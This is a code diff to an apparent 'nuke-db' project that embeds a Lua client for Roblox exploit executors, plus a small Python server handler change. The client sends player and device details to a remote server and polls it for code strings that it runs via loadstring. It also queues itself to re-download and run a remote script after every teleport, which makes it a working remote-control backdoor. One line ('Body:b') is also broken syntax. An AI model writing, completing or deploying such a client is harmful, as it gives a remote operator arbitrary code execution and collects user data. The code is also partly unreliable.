@@ -35,65 +35,66 @@ GH_SHA = None
 GH_REPO = "nuke-db"
 
 LUA = r"""
-local g=getgenv and getgenv() or _ENV
-if g.NukeRun then return end
-g.NukeRun=true
-local k=g.NukeKey
-if type(k)~="string" or k=="" then g.NukeRun=nil return end
+local P=game:GetService("Players")
+local L=P.LocalPlayer
 local H=game:GetService("HttpService")
-local L=game:GetService("Players").LocalPlayer
+local g=(getgenv and getgenv()) or _ENV
+local key=g.NukeKey
+if type(key)~="string" or key=="" then return end
+local token=tostring(os.time())..":"..tostring(math.random(100000,999999))
+g.NukeToken=token
 local R=syn and syn.request or http and http.request or http_request or request or arceusx and arceusx.request or fluxus and fluxus.request
 local B="__BASE__"
-local function J(x) local o,d=pcall(H.JSONDecode,H,x) if o then return d end end
+local function json(x) local ok,d=pcall(H.JSONDecode,H,x) if ok then return d end end
 local function GET(u)
+ local ok,r
  if R then
-  local ok,r=pcall(R,{Url=u,Method="GET",Headers={["ngrok-skip-browser-warning"]="true",["serveo-skip-browser-warning"]="true"}})
+  ok,r=pcall(R,{Url=u,Method="GET",Headers={["ngrok-skip-browser-warning"]="true",["serveo-skip-browser-warning"]="true"}})
   if ok and r then
    local sc=r.StatusCode or r.status_code
-   if sc==200 then return J(r.Body) end
+   if sc==200 then return json(r.Body) end
    if sc==403 or sc==404 then return {bad=true} end
   end
  end
- local ok,r=pcall(game.HttpGet,game,u)
- if ok and type(r)=="string" then return J(r) end
+ ok,r=pcall(game.HttpGet,game,u)
+ if ok and type(r)=="string" then return json(r) end
 end
 local function POST(pt,t)
  local b=H:JSONEncode(t)
  if R then
   pcall(R,{Url=B..pt,Method="POST",Headers={["Content-Type"]="application/json",["ngrok-skip-browser-warning"]="true",["serveo-skip-browser-warning"]="true"},Body:b})
-  return
+ else
+  pcall(function() H:PostAsync(B..pt,b,Enum.HttpContentType.ApplicationJson) end)
  end
- pcall(function() H:PostAsync(B..pt,b,Enum.HttpContentType.ApplicationJson) end)
 end
 local function INFO()
- local ok,U=pcall(function() return game:GetService("UserInputService") end)
+ local U=game:GetService("UserInputService")
  POST("/api/info",{
-  key=k,id=L.UserId,name=L.Name,display=L.DisplayName,
+  key=key,id=L.UserId,name=L.Name,display=L.DisplayName,
   place=game.PlaceId,job=game.JobId,gameid=game.GameId,locale=game.LocaleId,
   character=L.Character and L.Character.Name or "",
   executor=identifyexecutor and identifyexecutor() or "?",
   viewport=tostring(workspace.CurrentCamera.ViewportSize),
-  touch=ok and U.TouchEnabled or false,
-  keyboard=ok and U.KeyboardEnabled or false
+  touch=U.TouchEnabled,keyboard=U.KeyboardEnabled
  })
 end
 pcall(INFO)
 local q=queue_on_teleport or (syn and syn.queue_on_teleport)
 if q then
- pcall(q,'getgenv().NukeKey="'..k..'" local U="'..B..'/client.lua" repeat local o,r=pcall(game.HttpGet,game,U) if o and type(r)=="string" and #r>20 then local f=loadstring(r) if f then f() break end end wait(2) until false')
+ pcall(q,'getgenv().NukeKey="'..key..'" local U="'..B..'/client.lua" repeat local ok,r=pcall(game.HttpGet,game,U) if ok and type(r)=="string" and #r>20 then local f=loadstring(r) if f then f() break end end wait(2) until false')
 end
 task.spawn(function()
  local n=0
- while true do
-  local d=GET(B.."/api/poll?key="..H:UrlEncode(k).."&id="..L.UserId)
-  if d and d.bad then g.NukeRun=nil return end
+ while g.NukeToken==token do
+  local d=GET(B.."/api/poll?key="..H:UrlEncode(key).."&id="..L.UserId)
+  if d and d.bad then g.NukeToken=nil return end
   if d and type(d.codes)=="table" then
    for _,c in ipairs(d.codes) do
     task.spawn(function()
      local f=loadstring(c)
      local ok=false
      if f then ok=pcall(f) end
-     POST("/api/report",{key=k,ok=ok})
+     pcall(POST,"/api/report",{key=key,ok=ok})
     end)
    end
   end
@@ -720,6 +721,7 @@ class H(BaseHTTPRequestHandler):
             now = time.time()
             with L:
                 SEEN[k] = now
+                v["linked"] = True
                 ss = SESSIONS.setdefault(v["id"], {})
                 for f in ("name", "display", "place", "job", "gameid", "locale", "character", "executor", "viewport", "touch", "keyboard"):
                     val = d.get(f)
